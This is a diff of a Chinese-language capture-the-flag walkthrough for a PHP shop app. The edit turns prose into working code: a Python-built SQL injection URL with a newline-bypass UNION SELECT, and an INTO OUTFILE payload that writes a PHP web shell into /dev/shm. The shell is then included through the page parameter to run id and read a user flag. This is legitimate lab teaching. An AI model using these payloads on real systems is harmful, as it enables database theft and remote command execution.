@@ -81,7 +81,16 @@ PHP ZipArchive 的条目数量和文件扩展名检查并不等于对解压后�
 100' UNION SELECT 1,(SELECT note FROM internal_notes WHERE id=1),3,4,5,6,7,8-- -1
 ~~~
 
-通过 GET 请求发送时，对 id 参数进行 URL 编码，并保留开头的换行。查询结果会进入商品详情模板的描述字段。检查响应内容，读取第二枚 Flag。
+使用 Python 生成包含真实换行的查询 URL，再访问输出的地址：
+
+~~~python
+from urllib.parse import urlencode
+
+value = "\\n100' UNION SELECT 1,(SELECT note FROM internal_notes WHERE id=1),3,4,5,6,7,8-- -1"
+print("http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": "product", "id": value}))
+~~~
+
+查询结果会进入商品详情模板的描述字段。检查响应内容，读取第二枚 Flag。
 
 ### 原理与漏洞根因
 
@@ -114,13 +123,19 @@ PHP ZipArchive 的条目数量和文件扩展名检查并不等于对解压后�
 ~~~python
 php = '<?php if(isset($_GET["cmd"])) system($_GET["cmd"]); ?>'
 payload_hex = php.encode().hex()
+path = "/dev/shm/zipping-" + "<random>" + ".php"
+sql = "\\n100' UNION SELECT 0x" + payload_hex + ",2,3,4,5,6,7,8 INTO OUTFILE '" + path + "'-- -1"
 ~~~
 
-利用商品编号过滤器的换行边界，将 UNION 查询结果通过 MariaDB SELECT ... INTO OUTFILE 写入一个新的 PHP 文件，例如 `/dev/shm/zipping-<随机值>.php`。文件必须使用一个尚不存在的随机名称，避免 OUTFILE 因目标文件已存在而失败。
+将 sql 放入 id 参数，并保留开头的换行。该查询会通过 MariaDB SELECT ... INTO OUTFILE 写入一个新的 PHP 文件。文件必须使用一个尚不存在的随机名称，避免 OUTFILE 因目标文件已存在而失败。
 
-写入后，调用商城的页面加载入口，将 page 参数设置为不带 `.php` 后缀的文件路径，并传入 cmd=id。页面加载逻辑会补上 `.php` 后缀并包含该文件。确认响应中的执行身份为 www-data。
+接着调用商城的页面加载入口。page 参数使用不带 `.php` 后缀的文件路径，cmd 参数先设置为 id：
 
-最后将 cmd 设置为读取 `/home/rektsu/user.txt`，从响应中读取第三枚 Flag。执行权限止于普通 Web 服务账户，不需要 SSH 或 Linux Root。
+~~~text
+http://TARGET_IP:8080/shop/index.php?page=/dev/shm/zipping-<random>&cmd=id
+~~~
+
+页面加载逻辑会补上 `.php` 后缀并包含该文件。确认响应中的执行身份为 www-data。最后将 cmd 设置为 cat /home/rektsu/user.txt，从响应中读取第三枚 Flag。执行权限止于普通 Web 服务账户，不需要 SSH 或 Linux Root。
 
 ### 原理与漏洞根因
 
